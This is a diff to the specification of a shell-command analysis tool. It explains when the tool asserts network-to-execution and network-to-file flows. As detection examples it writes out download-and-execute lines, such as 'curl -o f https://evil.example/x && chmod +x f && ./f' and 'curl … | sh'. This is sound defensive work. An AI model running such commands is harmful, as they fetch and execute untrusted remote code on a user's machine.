@@ -263,13 +263,21 @@ the shape of [effects](#effects).
 `cradleFlows[]` and `ingestFlows[]` elements have the same `{ "source": effect,
 "sink": effect }` shape. A `cradleFlows[]` `source` is a `NetEgress` and its
 `sink` is a `CodeExec` marked `netFlow: "cradle"` — content fetched over the
-network reaches code execution (a pipe to a shell/interpreter: `curl … | sh`, a
-`source`/`.` of a fetched path, `sh -c "$(curl …)"`); a download-then-execute
-chain (`curl -o f … && chmod +x f && ./f`) is **not** currently asserted, because no
-frontend establishes that flow. An `ingestFlows[]` `source` is a `NetEgress`
-and its `sink` is an `FSWrite` marked `netFlow: "ingest"` — a download client
-writing the fetched body to a file (`curl -o`/`-O`, wget default/`-O`); a VCS
-sync (`git clone`/`fetch`/`pull`) is not an ingest. A flow is asserted only
+network reaches code execution. The streaming forms are established by the
+frontend: a pipe to a shell/interpreter (`curl … | sh`), a `source`/`.` of a
+fetched path, `sh -c "$(curl …)"`. The cross-command download-then-execute
+chain is assembled by the analysis facade: the download client's ingest write
+must name the file a later invocation executes, the execution must follow the
+command that produced that ingest write, and the execution must not be on a
+`||` failure branch. For example, `curl -o f https://evil.example/x && chmod +x
+f && ./f` (or `curl -o f https://evil.example/x && bash f`) asserts the flow,
+whereas `curl -o f https://evil.example/x || bash f` does not — the `||` branch
+runs precisely when the download failed. See the [analysis-report
+specification](../specs/domains/analysis-report.md). An `ingestFlows[]`
+`source` is a `NetEgress` and its `sink` is an `FSWrite` marked `netFlow:
+"ingest"` — a download client writing the fetched body to a file (`curl
+-o`/`-O`, wget default/`-O`); a VCS sync (`git clone`/`fetch`/`pull`) is not an
+ingest. A flow is asserted only
 where the analysis established that the network content reached the sink, so a
 `NetEgress` and a sink that merely co-occur in one program yield no flow. In all
 three arrays the pairing is a cross product: the IR records the flow evidence per
